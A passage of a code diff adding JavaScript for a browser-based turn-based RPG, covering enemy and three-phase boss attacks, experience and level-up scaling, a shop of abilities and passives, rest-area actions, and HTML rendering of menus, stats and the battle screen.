+            damage = Math.floor(damage / rageDefensePenalty);
+            
+            if (currentPlayer.passives.damage_reduction && damage > 0) {
+                damage = Math.floor(damage * 0.9);
+            }
+
+            if (damage > 0) {
+                addToBattleLog(logMessage);
+                currentPlayer.hp = Math.max(0, currentPlayer.hp - damage);
+            } else if (ability === 'regeneration') {
+                addToBattleLog(logMessage);
+            }
+            
+            currentPlayer.dodgeNext = false;
+            currentPlayer.tempDefenseBoost = 0;
+
+            if (currentPlayer.passives.rage_armor && Math.random() < 0.1 && damage > 0) {
+                currentPlayer.statusEffects.rage = 2;
+                addToBattleLog("Your berserker helm triggers! You enter a rage!");
+            }
+
+            if (currentPlayer.statusEffects.rage && currentPlayer.statusEffects.rage > 0) {
+                currentPlayer.statusEffects.rage -= 1;
+                if (currentPlayer.statusEffects.rage <= 0) {
+                    delete currentPlayer.statusEffects.rage;
+                    addToBattleLog("Your rage subsides.");
+                }
+            }
+
+            if (currentPlayer.hp <= 0) {
+                if (currentPlayer.passives.revive_once) {
+                    const reviveHp = Math.floor(currentPlayer.maxHp * 0.5);
+                    currentPlayer.hp = reviveHp;
+                    delete currentPlayer.passives.revive_once;
+                    addToBattleLog("Phoenix Feather activates! You are revived with 50% HP!");
+                    gameState.playerTurn = true;
+                    render();
+                    return;
+                }
+                
+                addToBattleLog("You have been defeated! Game Over...");
+                gameState.battlePhase = 'defeat';
+                render();
+            } else {
+                setTimeout(() => {
+                    const statusResult = applyStatusEffects(currentPlayer, false);
+                    currentPlayer.hp = Math.max(0, currentPlayer.hp - statusResult.damage);
+                    
+                    if (statusResult.messages.length > 0) {
+                        statusResult.messages.forEach(msg => addToBattleLog(msg));
+                    }
+                    
+                    if (currentPlayer.hp <= 0) {
+                        addToBattleLog("You have been defeated! Game Over...");
+                        gameState.battlePhase = 'defeat';
+                        render();
+                    } else {
+                        gameState.playerTurn = true;
+                        render();
+                    }
+                }, 1000);
+            }
+        }
+
+        function bossAttack() {
+            const boss = gameState.enemy;
+            const currentPlayer = gameState.player;
+            
+            let attackName = '';
+            let damage = 0;
+            
+            const hpPercentage = boss.hp / boss.maxHp;
+            let phase = 1;
+            if (hpPercentage <= 0.33) phase = 3;
+            else if (hpPercentage <= 0.66) phase = 2;
+            
+            const attackRoll = Math.random();
+            
+            if (phase === 1) {
+                if (attackRoll < 0.4) {
+                    attackName = 'Shadow Blast';
+                    damage = calculateDamage(boss.attack, boss.level, currentPlayer.defense, 1.2);
+                } else if (attackRoll < 0.7) {
+                    attackName = 'Dark Strike';
+                    damage = calculateDamage(boss.attack, boss.level, currentPlayer.defense, 1.0);
+                } else {
+                    attackName = 'Dark Regeneration';
+                    const healAmount = Math.floor(boss.maxHp * 0.05);
+                    boss.hp = Math.min(boss.maxHp, boss.hp + healAmount);
+                    addToBattleLog(`The Shadow Lord uses ${attackName} and heals ${healAmount} HP!`);
+                    gameState.playerTurn = true;
+                    render();
+                    return;
+                }
+            } else if (phase === 2) {
+                if (attackRoll < 0.3) {
+                    attackName = 'Void Strike';
+                    damage = calculateDamage(boss.attack, boss.level, currentPlayer.defense, 1.5);
+                } else if (attackRoll < 0.6) {
+                    attackName = 'Shadow Blast';
+                    damage = calculateDamage(boss.attack, boss.level, currentPlayer.defense, 1.2);
+                    currentPlayer.statusEffects.burn = 3;
+                } else {
+                    attackName = 'Mass Debuff';
+                    currentPlayer.statusEffects.poison = 2;
+                    currentPlayer.statusEffects.burn = 2;
+                    addToBattleLog(`The Shadow Lord casts ${attackName}! You are poisoned and burned!`);
+                    gameState.playerTurn = true;
+                    render();
+                    return;
+                }
+            } else {
+                if (attackRoll < 0.4) {
+                    attackName = 'Final Devastation';
+                    damage = calculateDamage(boss.attack, boss.level, currentPlayer.defense, 2.0);
+                } else if (attackRoll < 0.7) {
+                    attackName = 'Void Strike';
+                    damage = calculateDamage(boss.attack, boss.level, currentPlayer.defense, 1.5);
+                } else {
+                    attackName = 'Shadow Storm';
+                    damage = calculateDamage(boss.attack, boss.level, currentPlayer.defense, 1.3);
+                    currentPlayer.statusEffects.stun = 1;
+                }
+            }
+            
+            // Check for block chance
+            if (currentPlayer.passives.block_chance && Math.random() * 100 < currentPlayer.passives.block_chance) {
+                addToBattleLog(`The Shadow Lord uses ${attackName} but you block it!`);
+                gameState.playerTurn = true;
+                render();
+                return;
+            }
+
+            // Check for dodge
+            const dodgeChance = currentPlayer.passives.dodge_bonus || 0;
+            const baseDodgeChance = currentPlayer.dodgeNext ? 100 : dodgeChance;
+            
+            if (Math.random() * 100 < baseDodgeChance) {
+                addToBattleLog(`The Shadow Lord uses ${attackName} but you dodge!`);
+                currentPlayer.dodgeNext = false;
+                gameState.playerTurn = true;
+                render();
+                return;
+            }
+
+            // Apply damage
+            if (currentPlayer.passives.damage_reduction) {
+                damage = Math.floor(damage * 0.9);
+            }
+
+            addToBattleLog(`The Shadow Lord uses ${attackName} for ${damage} damage!`);
+
+            currentPlayer.hp = Math.max(0, currentPlayer.hp - damage);
+            currentPlayer.dodgeNext = false;
+            currentPlayer.tempDefenseBoost = 0;
+
+            if (currentPlayer.hp <= 0) {
+                if (currentPlayer.passives.revive_once) {
+                    const reviveHp = Math.floor(currentPlayer.maxHp * 0.5);
+                    currentPlayer.hp = reviveHp;
+                    delete currentPlayer.passives.revive_once;
+                    addToBattleLog("Phoenix Feather activates! You are revived with 50% HP!");
+                    gameState.playerTurn = true;
+                    render();
+                    return;
+                }
+                
+                addToBattleLog("You have been defeated by the Shadow Lord! Game Over...");
+                gameState.battlePhase = 'defeat';
+                render();
+            } else {
+                setTimeout(() => {
+                    const statusResult = applyStatusEffects(currentPlayer, false);
+                    currentPlayer.hp = Math.max(0, currentPlayer.hp - statusResult.damage);
+                    
+                    if (statusResult.messages.length > 0) {
+                        statusResult.messages.forEach(msg => addToBattleLog(msg));
+                    }
+                    
+                    if (currentPlayer.hp <= 0) {
+                        addToBattleLog("You have been defeated! Game Over...");
+                        gameState.battlePhase = 'defeat';
+                        render();
+                    } else {
+                        gameState.playerTurn = true;
+                        render();
+                    }
+                }, 1000);
+            }
+        }
+
+        function victory() {
+            const currentPlayer = gameState.player;
+            const defeatedEnemy = gameState.enemy;
+            
+            let expGained = defeatedEnemy.expReward;
+            let coinsGained = defeatedEnemy.coinReward;
+            
+            if (currentPlayer.passives.exp_boost) {
+                expGained = Math.floor(expGained * 1.25);
+            }
+            if (currentPlayer.passives.coin_boost) {
+                coinsGained = Math.floor(coinsGained * 1.5);
+            }
+            
+            currentPlayer.exp += expGained;
+            currentPlayer.wins += 1;
+            currentPlayer.coins += coinsGained;
+
+            if (currentPlayer.passives.kill_heal) {
+                const killHeal = Math.floor(currentPlayer.maxHp * 0.2);
+                currentPlayer.hp = Math.min(currentPlayer.maxHp, currentPlayer.hp + killHeal);
+                addToBattleLog(`Bloodlust Gem heals you for ${killHeal} HP!`);
+            }
+
+            const soulWeapon = currentPlayer.items.find(item => item.effect === 'soul_weapon');
+            if (soulWeapon) {
+                currentPlayer.currentMana = Math.min(currentPlayer.maxMana, currentPlayer.currentMana + 1);
+                addToBattleLog("Soul Reaper grants you 1 mana!");
+            }
+
+            let leveledUp = false;
+            while (currentPlayer.exp >= currentPlayer.expToNext) {
+                currentPlayer.exp -= currentPlayer.expToNext;
+                currentPlayer.level += 1;
+                
+                // New progressive leveling system
+                let expMultiplier = 1;
+                
+                if (currentPlayer.level >= 50) {
+                    expMultiplier = 10; // MUCH MUCH slower after level 50
+                } else if (currentPlayer.level >= 40) {
+                    expMultiplier = 6; // Much slower after level 40
+                } else if (currentPlayer.level >= 30) {
+                    expMultiplier = 3.5; // Slower after level 30
+                } else if (currentPlayer.level >= 20) {
+                    expMultiplier = 2; // Slow after level 20
+                }
+
+                currentPlayer.expToNext = Math.floor((currentPlayer.level * 50 + 50) * expMultiplier);
+                
+                const hpIncrease = Math.floor(currentPlayer.baseHp * 0.15);
+                const attackIncrease = Math.floor(currentPlayer.baseAttack * 0.12);
+                const defenseIncrease = Math.floor(currentPlayer.baseDefense * 0.1);
+                const manaIncrease = Math.floor(currentPlayer.baseMana * 0.1);
+                
+                currentPlayer.baseHp += hpIncrease;
+                currentPlayer.baseAttack += attackIncrease;
+                currentPlayer.baseDefense += defenseIncrease;
+                currentPlayer.baseMana += manaIncrease;
+                
+                currentPlayer.maxHp = currentPlayer.baseHp;
+                currentPlayer.maxMana = currentPlayer.baseMana;
+                currentPlayer.attack = currentPlayer.baseAttack;
+                currentPlayer.defense = currentPlayer.baseDefense;
+                
+                leveledUp = true;
+            }
+
+            addToBattleLog(`Victory! You gained ${expGained} EXP and ${coinsGained} coins!`);
+            if (leveledUp) {
+                addToBattleLog(`LEVEL UP! You are now level ${currentPlayer.level}!`);
+            }
+            
+            gameState.battlePhase = 'victory';
+            
+            const newBattleCount = gameState.battleCount + 1;
+            gameState.battleCount = newBattleCount;
+            
+            if (newBattleCount >= gameState.roundsUntilRest) {
+                gameState.battlePhase = 'rest';
+                const nextRestInterval = Math.random() < 0.5 ? 3 : 4;
+                gameState.roundsUntilRest = nextRestInterval;
+                gameState.battleCount = 0;
+                gameState.hasRested = false;
+                gameState.shopItems = generateShop();
+            }
+            
+            render();
+        }
+
+        function midFightRest() {
+            if (!gameState.playerTurn || !gameState.player || !gameState.enemy) return;
+            
+            const manaRecovery = Math.floor(gameState.player.maxMana * 0.4);
+            gameState.player.currentMana = Math.min(gameState.player.maxMana, gameState.player.currentMana + manaRecovery);
+            
+            addToBattleLog(`You rest and recover ${manaRecovery} mana...`);
+            
+            const enemyAttackChance = Math.random();
+            
+            if (enemyAttackChance < 0.7) {
+                addToBattleLog("The enemy takes advantage of your rest!");
+                gameState.playerTurn = false;
+                setTimeout(() => enemyAttack(), 1500);
+            } else {
+                addToBattleLog("Lucky! The enemy hesitates and doesn't attack.");
+            }
+        }
+
+        function nextBattle() {
+            generateEnemy();
+            render();
+        }
+
+        // Fixed purchaseItem function
+        function purchaseItem(item) {
+            if (gameState.player.coins < item.cost) {
+                addToBattleLog(`Not enough coins! You need ${item.cost} coins.`);
+                return;
+            }
+
+            // Check if player already has this specific item/ability
+            const alreadyPurchased = gameState.player.purchasedItems.some(purchased => 
+                purchased.name === item.name && purchased.effect === item.effect
+            );
+
+            if (alreadyPurchased) {
+                addToBattleLog(`You already have ${item.name}!`);
+                return;
+            }
+            
+            gameState.player.coins -= item.cost;
+            gameState.player.purchasedItems.push(item); // Track the purchase
+            
+            switch (item.effect) {
+                case 'attack':
+                case 'magic':
+                    gameState.player.attack += item.bonus;
+                    gameState.player.baseAttack += item.bonus; // Also update base for level ups
+                    break;
+                case 'defense':
+                    gameState.player.defense += item.bonus;
+                    gameState.player.baseDefense += item.bonus;
+                    break;
+                case 'heavy_defense':
+                    gameState.player.defense += item.bonus;
+                    gameState.player.baseDefense += item.bonus;
+                    gameState.player.passives.dodge_penalty = (gameState.player.passives.dodge_penalty || 0) + 5;
+                    break;
+                case 'health':
+                    gameState.player.maxHp += item.bonus;
+                    gameState.player.baseHp += item.bonus;
+                    gameState.player.hp += item.bonus;
+                    break;
+                case 'mana':
+                    gameState.player.maxMana += item.bonus;
+                    gameState.player.baseMana += item.bonus;
+                    gameState.player.currentMana += item.bonus;
+                    break;
+                // Ability purchases - add skills to extraSkills
+                case 'freeze':
+                    if (!gameState.player.extraSkills.includes('Frost Bolt')) {
+                        gameState.player.extraSkills.push('Frost Bolt');
+                    }
+                    break;
+                case 'lifesteal':
+                    if (!gameState.player.extraSkills.includes('Vampire Strike')) {
+                        gameState.player.extraSkills.push('Vampire Strike');
+                    }
+                    break;
+                case 'rage':
+                    if (!gameState.player.extraSkills.includes('Berserker Rage')) {
+                        gameState.player.extraSkills.push('Berserker Rage');
+                    }
+                    break;
+                case 'chain_lightning':
+                    if (!gameState.player.extraSkills.includes('Chain Lightning')) {
+                        gameState.player.extraSkills.push('Chain Lightning');
+                    }
+                    break;
+                case 'shadow_step':
+                    if (!gameState.player.extraSkills.includes('Shadow Step')) {
+                        gameState.player.extraSkills.push('Shadow Step');
+                    }
+                    break;
+                case 'meteor':
+                    if (!gameState.player.extraSkills.includes('Meteor Strike')) {
+                        gameState.player.extraSkills.push('Meteor Strike');
+                    }
+                    break;
+                case 'divine_heal':
+                    if (!gameState.player.extraSkills.includes('Divine Heal')) {
+                        gameState.player.extraSkills.push('Divine Heal');
+                    }
+                    break;
+                case 'time_stop':
+                    if (!gameState.player.extraSkills.includes('Time Stop')) {
+                        gameState.player.extraSkills.push('Time Stop');
+                    }
+                    break;
+                case 'soul_burn':
+                    if (!gameState.player.extraSkills.includes('Soul Burn')) {
+                        gameState.player.extraSkills.push('Soul Burn');
+                    }
+                    break;
+                // Weapon effects
+                case 'poison_weapon':
+                case 'burn_weapon':
+                case 'freeze_weapon':
+                case 'lifesteal_weapon':
+                case 'shock_weapon':
+                case 'soul_weapon':
+                    gameState.player.attack += item.bonus;
+                    gameState.player.baseAttack += item.bonus;
+                    gameState.player.items.push(item);
+                    break;
+                // Passive effects
+                case 'dodge_bonus':
+                    gameState.player.passives.dodge_bonus = (gameState.player.passives.dodge_bonus || 0) + item.bonus;
+                    break;
+                case 'rage_armor':
+                    gameState.player.passives.rage_armor = true;
+                    break;
+                case 'mana_regen':
+                    gameState.player.passives.mana_regen = true;
+                    break;
+                case 'block_chance':
+                    gameState.player.passives.block_chance = (gameState.player.passives.block_chance || 0) + item.bonus;
+                    break;
+                case 'revive_once':
+                    gameState.player.passives.revive_once = true;
+                    break;
+                case 'crit_chance':
+                    gameState.player.passives.crit_chance = (gameState.player.passives.crit_chance || 0) + item.bonus;
+                    break;
+                case 'status_resist':
+                    gameState.player.passives.status_resist = (gameState.player.passives.status_resist || 0) + item.bonus;
+                    break;
+                case 'kill_heal':
+                    gameState.player.passives.kill_heal = true;
+                    break;
+                case 'exp_boost':
+                    gameState.player.passives.exp_boost = true;
+                    break;
+                case 'coin_boost':
+                    gameState.player.passives.coin_boost = true;
+                    break;
+                case 'mana_on_hit':
+                    gameState.player.passives.mana_on_hit = true;
+                    break;
+                case 'damage_reduction':
+                    gameState.player.passives.damage_reduction = true;
+                    break;
+                case 'low_hp_boost':
+                    gameState.player.passives.low_hp_boost = true;
+                    break;
+            }
+            
+            addToBattleLog(`Purchased ${item.name}! ${item.description}`);
+        }
+
+        function restAction(action) {
+            let logMessage = '';
+            
+            switch (action) {
+                case 'rest':
+                    if (gameState.hasRested) {
+                        logMessage = "You've already rested here! You can only rest once per rest area.";
+                        addToBattleLog(logMessage);
+                        return;
+                    }
+                    const healAmount = Math.floor(gameState.player.maxHp * 0.5);
+                    gameState.player.hp = Math.min(gameState.player.maxHp, gameState.player.hp + healAmount);
+                    logMessage = `You rest and recover ${healAmount} HP!`;
+                    gameState.hasRested = true;
+                    break;
+                case 'buyMana':
+                    const manaCost = gameState.player.level * 10;
+                    if (gameState.player.coins >= manaCost) {
+                        const manaAmount = Math.floor(gameState.player.maxMana * 0.4);
+                        gameState.player.currentMana = Math.min(gameState.player.maxMana, gameState.player.currentMana + manaAmount);
+                        gameState.player.coins -= manaCost;
+                        logMessage = `You buy ${manaAmount} mana for ${manaCost} coins!`;
+                    } else {
+                        logMessage = `Not enough coins! You need ${manaCost} coins.`;
+                    }
+                    break;
+                case 'fullHeal':
+                    const fullHealCost = gameState.player.level * 20;
+                    if (gameState.player.coins >= fullHealCost) {
+                        gameState.player.hp = gameState.player.maxHp;
+                        gameState.player.coins -= fullHealCost;
+                        logMessage = `You fully heal for ${fullHealCost} coins!`;
+                    } else {
+                        logMessage = `Not enough coins! You need ${fullHealCost} coins.`;
+                    }
+                    break;
+                case 'shop':
+                    gameState.battlePhase = 'shop';
+                    logMessage = 'You enter the shop...';
+                    break;
+                case 'continue':
+                    logMessage = 'You continue your journey...';
+                    break;
+            }
+            
+            addToBattleLog(logMessage);
+            
+            if (action === 'continue') {
+                generateEnemy();
+            } else {
+                render();
+            }
+        }
+
+        function restartGame() {
+            gameState = {
+                gameMode: null,
+                gameStarted: false,
+                player: null,
+                enemy: null,
+                battleLog: [],
+                playerTurn: true,
+                battlePhase: 'select',
+                roundsUntilRest: 0,
+                battleCount: 0,
+                totalRounds: 0,
+                shopItems: [],
+                hasRested: false
+            };
+            render();
+        }
+
+        function getStatusEffectDisplay(effects) {
+            const effectsList = [];
+            if (effects.poison > 0) effectsList.push(`🟢 Poison (${effects.poison})`);
+            if (effects.burn > 0) effectsList.push(`🔥 Burn (${effects.burn})`);
+            if (effects.freeze > 0) effectsList.push(`❄️ Frozen (${effects.freeze})`);
+            if (effects.rage > 0) effectsList.push(`😡 Rage (${effects.rage})`);
+            if (effects.stun > 0) effectsList.push(`⚡ Stunned (${effects.stun})`);
+            if (effects.fear > 0) effectsList.push(`😨 Fear (${effects.fear})`);
+            return effectsList;
+        }
+
+        function getPassiveDisplay(passives) {
+            const passiveList = [];
+            if (passives.crit_chance) passiveList.push(`💥 ${passives.crit_chance}% Crit`);
+            if (passives.dodge_bonus) passiveList.push(`💨 ${passives.dodge_bonus}% Dodge`);
+            if (passives.block_chance) passiveList.push(`🛡️ ${passives.block_chance}% Block`);
+            if (passives.status_resist) passiveList.push(`🧿 ${passives.status_resist}% Status Resist`);
+            if (passives.damage_reduction) passiveList.push(`🛡️ 10% Damage Reduction`);
+            if (passives.exp_boost) passiveList.push(`📚 +25% EXP`);
+            if (passives.coin_boost) passiveList.push(`💰 +50% Coins`);
+            if (passives.kill_heal) passiveList.push(`🩸 Kill Heal`);
+            if (passives.mana_on_hit) passiveList.push(`⚡ Mana on Hit`);
+            if (passives.mana_regen) passiveList.push(`🔮 Mana Regen`);
+            if (passives.rage_armor) passiveList.push(`😡 Rage Trigger`);
+            if (passives.low_hp_boost) passiveList.push(`💢 Adrenaline`);
+            if (passives.revive_once) passiveList.push(`🔥 Phoenix Feather`);
+            return passiveList;
+        }
+
+        // Render Functions
+        function renderMainMenu() {
+            return `
+                <div class="min-h-screen bg-gradient-to-br from-purple-900 via-blue-900 to-indigo-900 flex items-center justify-center p-4">
+                    <div class="bg-black bg-opacity-60 rounded-lg p-8 max-w-md w-full">
+                        <h1 class="text-3xl font-bold text-white text-center mb-2">
+                            ⭐ Enhanced RPG Adventure
+                        </h1>
+                        <p class="text-center text-gray-300 mb-8 text-sm">Choose Your Adventure</p>
+                        
+                        <div class="space-y-4">
+                            <button onclick="setGameMode('infinity')" class="w-full bg-gradient-to-r from-blue-600 to-purple-600 hover:from-blue-500 hover:to-purple-500 text-white p-6 rounded-lg transition-all duration-200">
+                                <div class="text-center">
+                                    <div class="text-xl font-bold mb-2">♾️ Infinity Mode</div>
+                                    <div class="text-sm opacity-75">
+                                        Battle endless waves of enemies that get progressively harder!
+                                    </div>
+                                </div>
+                            </button>
+                            
+                            <button onclick="setGameMode('boss')" class="w-full bg-gradient-to-r from-red-600 to-orange-600 hover:from-red-500 hover:to-orange-500 text-white p-6 rounded-lg transition-all duration-200">
+                                <div class="text-center">
+                                    <div class="text-xl font-bold mb-2">👑 Boss Challenge</div>
+                                    <div class="text-sm opacity-75">
+                                        Survive 250 rounds to face the ultimate boss!
+                                    </div>
+                                </div>
+                            </button>
+                        </div>
+                    </div>
+                </div>
+            `;
+        }
+
+        function renderClassSelection() {
+            const modeTitle = gameState.gameMode === 'infinity' ? '♾️ Infinity Mode' : '👑 Boss Challenge';
+            const goalText = gameState.gameMode === 'boss' ? 
+                '<div class="bg-red-900 bg-opacity-50 p-3 rounded-lg mb-4 text-center"><p class="text-yellow-300 text-sm">🎯 Goal: Reach round 250 to face the Shadow Lord!</p></div>' : '';
+            
+            const classButtons = classes.map((cls, index) => `
+                <button onclick="selectClass(${index})" class="w-full bg-gradient-to-r from-blue-600 to-purple-600 hover:from-blue-500 hover:to-purple-500 text-white p-4 rounded-lg transition-all duration-200 flex items-center justify-between">
+                    <div class="flex items-center">
+                        <span class="text-2xl mr-4">${cls.icon}</span>
+                        <div class="text-left">
+                            <div class="font-bold">${cls.name}</div>
+                            <div class="text-sm opacity-75">
+                                HP: ${cls.baseHp} | ATK: ${cls.baseAttack} | DEF: ${cls.baseDefense} | MP: ${cls.baseMana}
+                            </div>
+                            <div class="text-xs opacity-60 mt-1">
+                                ${cls.specialEffect === 'poison' ? '🟢 Poison abilities' : ''}
+                                ${cls.specialEffect === 'burn' ? '🔥 Burn abilities' : ''}
+                                ${!cls.specialEffect ? '⚔️ Balanced combat' : ''}
+                                • Slash gives 5 mana!
+                            </div>
+                        </div>
+                    </div>
+                </button>
+            `).join('');
+
+            return `
+                <div class="min-h-screen bg-gradient-to-br from-purple-900 via-blue-900 to-indigo-900 flex items-center justify-center p-4">
+                    <div class="bg-black bg-opacity-50 rounded-lg p-8 max-w-md w-full">
+                        <button onclick="backToMenu()" class="text-gray-400 hover:text-white mb-4 text-sm">
+                            ← Back to Menu
+                        </button>
+                        
+                        <h1 class="text-3xl font-bold text-white text-center mb-2">${modeTitle}</h1>
+                        <h2 class="text-xl text-white text-center mb-6">Choose Your Class</h2>
+                        
+                        ${goalText}
+                        
+                        <div class="space-y-4">
+                            ${classButtons}
+                        </div>
+                    </div>
+                </div>
+            `;
+        }
+
+        function renderGame() {
+            const player = gameState.player;
+            const enemy = gameState.enemy;
+            
+            const playerStatusEffects = player.statusEffects && Object.keys(player.statusEffects).length > 0 ? 
+                `<div class="text-xs mt-1">${getStatusEffectDisplay(player.statusEffects).join(' ')}</div>` : '';
+            
+            const playerPassives = player.passives && Object.keys(player.passives).length > 0 ? 
+                `<div class="text-xs mt-1 text-green-300">${getPassiveDisplay(player.passives).slice(0, 3).join(' ')}${getPassiveDisplay(player.passives).length > 3 ? '...' : ''}</div>` : '';
+            
+            const bossProgressBar = gameState.gameMode === 'boss' && gameState.totalRounds < 250 ? `
+                <div class="text-center mt-2">
+                    <div class="text-yellow-400 text-sm">Progress to Boss Fight:</div>
+                    <div class="w-full bg-gray-700 rounded-full h-3 mt-1">
+                        <div class="bg-gradient-to-r from-yellow-400 to-red-500 h-3 rounded-full transition-all duration-300" style="width: ${(gameState.totalRounds / 250) * 100}%"></div>
+                    </div>
+                    <div class="text-xs text-gray-300 mt-1">${250 - gameState.totalRounds} rounds remaining</div>
+                </div>
+            ` : '';
+
+            const battleCountDisplay = gameState.battlePhase !== 'rest' && gameState.battlePhase !== 'shop' && gameState.battlePhase !== 'final_boss' && gameState.battlePhase !== 'game_complete' ? 
+                `<div class="text-center text-white text-sm mt-2">Battles until rest: ${gameState.roundsUntilRest - gameState.battleCount}</div>` : '';
+
+            return `
+                <div class="min-h-screen bg-gradient-to-br from-purple-900 via-blue-900 to-indigo-900 p-4">
+                    <div class="max-w-4xl mx-auto">
+                        <!-- Player Stats -->
+                        <div class="bg-black bg-opacity-50 rounded-lg p-4 mb-4">
+                            <div class="flex items-center justify-between text-white">
+                                <div class="flex items-center">
+                                    <span class="text-2xl mr-3">${classes.find(c => c.name === player.name)?.icon}</span>
+                                    <div>
+                                        <div class="font-bold">${player.name} - Level ${player.level}</div>
+                                        <div class="text-sm">
+                                            Wins: ${player.wins} | 
+                                            ${gameState.gameMode === 'boss' ? `Round: ${gameState.totalRounds}/250` : ''}
+                                            ${gameState.gameMode === 'infinity' ? `Round: ${gameState.totalRounds}` : ''}
+                                        </div>
+                                        ${playerStatusEffects}
+                                        ${playerPassives}
+                                    </div>
+                                </div>
+                                <div class="text-right">
+                                    <div class="flex items-center text-yellow-400 mb-1">
+                                        <span class="mr-1">🪙</span>
+                                        ${player.coins} coins
+                                    </div>
+                                    <div class="text-sm">EXP: ${player.exp}/${player.expToNext}</div>
+                                    <div class="w-32 bg-gray-700 rounded-full h-2 mt-1">
+                                        <div class="bg-yellow-400 h-2 rounded-full transition-all duration-300" style="width: ${(player.exp / player.expToNext) * 100}%"></div>
+                                    </div>
+                                </div>
+                            </div>
+                            
+                            <div class="grid grid-cols-2 gap-4 mt-3 text-white text-sm">
+                                <div>
+                                    <div class="flex items-center mb-1">
+                                        <span class="mr-2 text-red-400">❤️</span>
+                                        HP: ${player.hp}/${player.maxHp}
+                                    </div>
+                                    <div class="w-full bg-gray-700 rounded-full h-2">
+                                        <div class="bg-red-500 h-2 rounded-full transition-all duration-300" style="width: ${(player.hp / player.maxHp) * 100}%"></div>
+                                    </div>
+                                </div>
+                                <div>
+                                    <div class="flex items-center mb-1">
+                                        <span class="mr-2 text-blue-400">⚡</span>
+                                        Mana: ${player.currentMana}/${player.maxMana}
+                                    </div>
+                                    <div class="w-full bg-gray-700 rounded-full h-2">
+                                        <div class="bg-blue-500 h-2 rounded-full transition-all duration-300" style="width: ${(player.currentMana / player.maxMana) * 100}%"></div>
+                                    </div>
+                                </div>
+                            </div>
+                            
+                            ${battleCountDisplay}
+                            ${bossProgressBar}
+                        </div>
+
+                        <!-- Battle Area -->
+                        <div class="grid grid-cols-1 lg:grid-cols-2 gap-4">
+                            <!-- Enemy -->
+                            <div class="bg-black bg-opacity-50 rounded-lg p-6">
+                                ${renderEnemyArea()}
+                            </div>
+
+                            <!-- Actions -->
+                            <div class="bg-black bg-opacity-50 rounded-lg p-6">
+                                ${renderActionArea()}
+                            </div>
+                        </div>
+
+                        <!-- Battle Log -->
+                        <div class="bg-black bg-opacity-50 rounded-lg p-4 mt-4">
+                            <h3 class="text-white font-bold mb-2">Battle Log</h3>
+                            <div class="bg-gray-900 rounded p-3 h-32 overflow-y-auto text-white text-sm battle-log">
+                                ${gameState.battleLog.map(log => `<div class="mb-1">${log}</div>`).join('')}
+                            </div>
+                        </div>
+                    </div>
+                </div>
+            `;
+        }
+
+        function renderEnemyArea() {
+            const enemy = gameState.enemy;
+            
+            if (gameState.battlePhase === 'rest') {
+                return `
+                    <div class="text-center text-white">
+                        <div class="w-24 h-24 bg-green-600 rounded-full mx-auto mb-4 flex items-center justify-center">
+                            <span class="text-2xl">🏕️</span>
+                        </div>
+                        <h3 class="text-xl font-bold mb-2">Rest Area</h3>
+                        <p class="text-sm opacity-75">Take a break and recover your strength!</p>
+                        ${gameState.hasRested ? '<p class="text-xs text-yellow-300 mt-2">✓ You\'ve already rested here</p>' : ''}
+                    </div>
+                `;
+            }
+            
+            if (gameState.battlePhase === 'shop') {
+                return `
+                    <div class="text-center text-white">
+                        <div class="w-24 h-24 bg-blue-600 rounded-full mx-auto mb-4 flex items-center justify-center">
+                            <span class="text-3xl">🛒</span>
+                        </div>
+                        <h3 class="text-xl font-bold mb-2">Merchant Shop</h3>
+                        <p class="text-sm opacity-75">Buy weapons, abilities, and equipment!</p>
+                    </div>
+                `;
+            }
+
+            if (gameState.battlePhase === 'game_complete') {
+                return `
+                    <div class="text-center text-white">
+                        <div class="w-24 h-24 bg-gradient-to-br from-yellow-400 to-orange-500 rounded-full mx-auto mb-4 flex items-center justify-center border-4 border-yellow-300 shadow-lg shadow-yellow-400/50">
+                            <span class="text-3xl">👑</span>
+                        </div>
+                        <h3 class="text-2xl font-bold mb-2 text-yellow-400">🎉 VICTORY! 🎉</h3>
+                        <p class="text-sm opacity-75">You have conquered the Shadow Lord!</p>
+                    </div>
+                `;
+            }
+
+            if (enemy && gameState.battlePhase !== 'rest' && gameState.battlePhase !== 'shop' && gameState.battlePhase !== 'game_complete') {
+                const enemyStatusEffects = enemy.statusEffects && Object.keys(enemy.statusEffects).length > 0 ? 
+                    `<div class="text-xs mt-2">${getStatusEffectDisplay(enemy.statusEffects).join(' ')}</div>` : '';
+                
+                const bossPhaseText = enemy.isBoss ? `
+                    <div class="text-xs mt-2 text-red-300">
+                        ${enemy.hp > enemy.maxHp * 0.66 ? "Phase 1: Building Power" : ""}
+                        ${enemy.hp <= enemy.maxHp * 0.66 && enemy.hp > enemy.maxHp * 0.33 ? "Phase 2: Unleashing Darkness" : ""}
+                        ${enemy.hp <= enemy.maxHp * 0.33 ? "Phase 3: Final Desperation" : ""}
+                    </div>
+                ` : '';
+
+                return `
+                    <div class="text-center text-white">
+                        <div class="${enemy.color} w-24 h-24 rounded-full mx-auto mb-4 flex items-center justify-center ${enemy.isBoss ? 'border-4 border-red-500 shadow-lg shadow-red-500/50' : ''}">
+                            <span class="text-2xl font-bold">
+                                ${enemy.isBoss ? '👑' : '👹'}
+                            </span>
+                        </div>
+                        <h3 class="text-xl font-bold mb-2 ${enemy.isBoss ? 'text-red-400' : ''}">
+                            ${enemy.name}
+                            ${enemy.isBoss ? '<span class="text-yellow-400 ml-2">👑</span>' : ''}
+                        </h3>
+                        <div class="mb-2">HP: ${enemy.hp}/${enemy.maxHp}</div>
+                        <div class="w-full bg-gray-700 rounded-full h-3">
+                            <div class="${enemy.isBoss ? 'bg-gradient-to-r from-red-500 to-purple-500' : 'bg-red-500'} h-3 rounded-full transition-all duration-300" style="width: ${(enemy.hp / enemy.maxHp) * 100}%"></div>
+                        </div>
+                        <div class="text-sm mt-2 opacity-75">
+                            ATK: ${enemy.attack} | DEF: ${enemy.defense}
+                        </div>
+                        ${bossPhaseText}
+                        ${enemyStatusEffects}
+                    </div>
+                `;
+            }
+            
+            return '';
+        }
+
+        function renderActionArea() {
+            if ((gameState.battlePhase === 'battle' || gameState.battlePhase === 'final_boss') && gameState.playerTurn) {
+                const allSkills = [...gameState.player.skills, ...gameState.player.extraSkills];
+                const skillButtons = allSkills.map((skill, index) => {
+                    const manaCost = getManaCost(skill, index);
+                    const canUse = gameState.player.currentMana >= manaCost;
+                    const isSlash = skill === 'Slash';
+                    
+                    return `
+                        <button onclick="playerAttack(${index})" ${!canUse ? 'disabled' : ''} 
+                                class="p-3 rounded-lg text-left transition-all duration-200 ${canUse ? (isSlash ? 'bg-blue-600 hover:bg-blue-500' : 'bg-green-600 hover:bg-green-500') + ' text-white' : 'bg-gray-600 text-gray-400 cursor-not-allowed'}">
